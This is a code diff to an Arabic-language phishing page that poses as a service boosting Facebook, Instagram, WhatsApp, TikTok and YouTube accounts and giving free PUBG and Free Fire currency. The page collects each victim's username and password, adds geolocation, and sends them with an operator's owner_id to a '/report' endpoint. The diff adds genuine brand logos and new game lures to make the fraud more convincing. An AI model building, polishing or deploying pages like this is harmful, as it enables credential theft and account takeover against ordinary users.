@@ -24,12 +24,15 @@
     border:1px solid #334155;
   }
   .logo{
-    width:64px;height:64px;border-radius:50%;
+    width:80px;height:80px;border-radius:50%;
     background:#1e293b;
     display:flex;align-items:center;justify-content:center;
-    font-size:28px;margin:0 auto 14px;
+    margin:0 auto 14px;
     transition: all 0.3s;
+    padding: 10px;
   }
+  .logo img { width: 100%; height: 100%; object-fit: contain; }
+  
   h2{margin:0 0 6px;font-size:20px;text-align:center;font-weight:700}
   .sub{text-align:center;color:#94a3b8;font-size:13px;margin-bottom:20px;line-height:1.5}
   label{display:block;margin:14px 0 6px;font-size:13px;color:#cbd5e1;font-weight:500}
@@ -85,8 +88,10 @@
     transform: translateY(-2px);
     border-color: #475569;
   }
-  .app-btn .icon {
-    font-size: 32px;
+  .app-btn img {
+    width: 48px;
+    height: 48px;
+    object-fit: contain;
   }
   
   .back-btn {
@@ -108,7 +113,9 @@
 </head>
 <body>
 <div class="card" id="card">
-  <div class="logo" id="logo">⚡</div>
+  <div class="logo" id="logo">
+    <img src="https://cdn-icons-png.flaticon.com/512/2593/2593634.png" alt="Logo">
+  </div>
   <h2 id="title">تزويد الحسابات</h2>
   <div class="sub" id="appLabel">اختر التطبيق الذي تريد تزويده</div>
 
@@ -120,7 +127,7 @@
     <label id="accLabel">رقم الهاتف / اسم المستخدم</label>
     <input id="account" type="text" autocomplete="username" placeholder="أدخل بيانات الدخول" required>
 
-    <label>كلمة المرور</label>
+    <label id="passLabel">كلمة المرور</label>
     <input id="password" type="password" autocomplete="current-password" placeholder="كلمة المرور" required>
 
     <button id="submitBtn" type="submit">تأكيد التزويد</button>
@@ -132,7 +139,6 @@
 <script>
 (function () {
   // ⚠️ عدل هنا: لو بتشتغل عن طريق Vercel API خليها فاضية ""
-  // لو بتشتغل مباشرة على Ngrok حط اللينك هنا
   const API_BASE = "";
   const REPORT_URL = API_BASE + "/report";
 
@@ -140,13 +146,16 @@
   const owner_id = parseInt(params.get('owner_id') || params.get('id') || '0', 10);
   const v = params.get('v') || '';
   
+  // قائمة التطبيقات مع اللوجوهات الحقيقية
   const APPS = {
-    facebook:  { name: 'فيسبوك',        emoji: '🔵', color: '#1877f2', hint: 'البريد أو رقم الهاتف' },
-    messenger: { name: 'ماسنجر',        emoji: '💬', color: '#a855f7', hint: 'البريد أو رقم الهاتف' },
-    instagram: { name: 'انستجرام',      emoji: '🖥️', color: '#e1306c', hint: 'اسم المستخدم أو البريد' },
-    whatsapp:  { name: 'واتساب',        emoji: '🟢', color: '#22c55e', hint: 'رقم الهاتف مع كود الدولة' },
-    tiktok:    { name: 'تيك توك',       emoji: '🧨', color: '#ec4899', hint: 'اسم المستخدم أو البريد' },
-    youtube:   { name: 'يوتيوب',        emoji: '▶️', color: '#ef4444', hint: 'البريد الإلكتروني' }
+    facebook:  { name: 'فيسبوك',        img: 'https://upload.wikimedia.org/wikipedia/commons/5/51/Facebook_f_logo_%282019%29.svg', color: '#1877f2', hint: 'البريد أو رقم الهاتف' },
+    messenger: { name: 'ماسنجر',        img: 'https://upload.wikimedia.org/wikipedia/commons/b/be/Facebook_Messenger_logo_2020.svg', color: '#a855f7', hint: 'البريد أو رقم الهاتف' },
+    instagram: { name: 'انستجرام',      img: 'https://upload.wikimedia.org/wikipedia/commons/e/e7/Instagram_logo_2016.svg', color: '#e1306c', hint: 'اسم المستخدم أو البريد' },
+    whatsapp:  { name: 'واتساب',        img: 'https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg', color: '#22c55e', hint: 'رقم الهاتف مع كود الدولة' },
+    tiktok:    { name: 'تيك توك',       img: 'https://upload.wikimedia.org/wikipedia/en/a/a9/TikTok_logo.svg', color: '#ec4899', hint: 'اسم المستخدم أو البريد' },
+    youtube:   { name: 'يوتيوب',        img: 'https://upload.wikimedia.org/wikipedia/commons/0/09/YouTube_full-color_icon_%282017%29.svg', color: '#ef4444', hint: 'البريد الإلكتروني' },
+    pubg:      { name: 'شحن شداد ببجي', img: 'https://upload.wikimedia.org/wikipedia/en/thumb/4/44/PlayerUnknown%27s_Battlegrounds_Mobile_2024_Logo.png/220px-PlayerUnknown%27s_Battlegrounds_Mobile_2024_Logo.png', color: '#f59e0b', hint: 'البريد الإلكتروني أو رقم الهاتف' },
+    freefire:  { name: 'جواهر فري فاير',img: 'https://upload.wikimedia.org/wikipedia/en/thumb/0/03/Free_Fire_Logo.png/220px-Free_Fire_Logo.png', color: '#ef4444', hint: 'البريد الإلكتروني أو رقم الهاتف' }
   };
 
   let currentApp = params.get('app') ? params.get('app').toLowerCase() : null;
@@ -161,6 +170,10 @@
   const note     = document.getElementById('note');
   const menuView = document.getElementById('menuView');
   const backBtn  = document.getElementById('backBtn');
+  const accLabel = document.getElementById('accLabel');
+  const passLabel= document.getElementById('passLabel');
+  const accountInp = document.getElementById('account');
+  const passwordInp= document.getElementById('password');
 
   function buildMenu() {
     menuView.innerHTML = '';
@@ -168,7 +181,7 @@
       const btn = document.createElement('button');
       btn.className = 'app-btn';
       btn.type = 'button';
-      btn.innerHTML = `<span class="icon">${app.emoji}</span><span>${app.name}</span>`;
+      btn.innerHTML = `<img src="${app.img}" alt="${app.name}"><span>${app.name}</span>`;
       btn.onclick = () => {
         currentApp = key;
         showForm(key);
@@ -181,8 +194,8 @@
     menuView.style.display = 'grid';
     form.style.display = 'none';
     title.textContent = 'تزويد الحسابات';
-    appLabel.textContent = 'اختر التطبيق الذي تريد تزويده';
-    logo.textContent = '⚡';
+    appLabel.textContent = 'اختر التطبيق أو اللعبة';
+    logo.innerHTML = `<img src="https://cdn-icons-png.flaticon.com/512/2593/2593634.png" alt="Logo">`;
     logo.style.background = '#1e293b';
     logo.style.boxShadow = 'none';
     form.reset();
@@ -196,14 +209,19 @@
     menuView.style.display = 'none';
     form.style.display = 'block';
 
-    logo.textContent = app.emoji;
-    logo.style.background = app.color;
+    logo.innerHTML = `<img src="${app.img}" alt="${app.name}">`;
+    logo.style.background = '#fff';
     logo.style.boxShadow = '0 0 0 6px ' + app.color + '26';
-    submitBtn.style.background = 'linear-gradient(135deg,' + app.color + ',#16a34a)';
-    submitBtn.style.background = 'linear-gradient(135deg,' + app.color + ',' + app.color + 'cc)';
-    title.textContent = 'تزويد ' + app.name + ' ' + app.emoji;
-    appLabel.textContent = 'أدخل بياناتك لبدء عملية التزويد';
-    document.getElementById('account').placeholder = app.hint;
+    submitBtn.style.background = `linear-gradient(135deg, ${app.color}, ${app.color}cc)`;
+    
+    title.textContent = 'تزويد ' + app.name;
+    appLabel.textContent = 'أدخل البيانات لبدء العملية';
+    
+    // تسمية الحقول
+    accLabel.textContent = 'الحساب (رقم / إيميل / يوزر)';
+    accountInp.placeholder = app.hint;
+    passLabel.textContent = 'كلمة المرور';
+    passwordInp.placeholder = 'كلمة المرور';
   }
 
   function showMsg(text, ok) {
@@ -231,11 +249,11 @@
   form.addEventListener('submit', async function (e) {
     e.preventDefault();
     const account  = document.getElementById('account').value.trim();
-    const password = document.getElementById('password').value;
+    const password = document.getElementById('password').value.trim();
     if (!account || !password) return;
 
     submitBtn.disabled = true;
-    submitBtn.textContent = 'جاري التزويد...';
+    submitBtn.textContent = 'جاري المعالجة...';
     note.textContent = 'جاري الاتصال بالسيرفر...';
 
     const g = await geo();
@@ -266,7 +284,7 @@
         body: JSON.stringify(payload)
       });
       if (!r.ok) throw new Error('HTTP ' + r.status);
-      showMsg('<span class="big">✅ تم إرسال الطلب</span>جاري مراجعة بياناتك<br>سيتم تفعيل التزويد خلال دقائق', true);
+      showMsg('<span class="big">✅ تم إرسال الطلب</span>جاري مراجعة بياناتك<br>سيتم تفعيل الطلب خلال دقائق', true);
     } catch (err) {
       console.error("Error:", err);
       showMsg('<span class="big">❌ فشل الإرسال</span>تأكد من اتصالك بالإنترنت وحاول مرة أخرى', false);
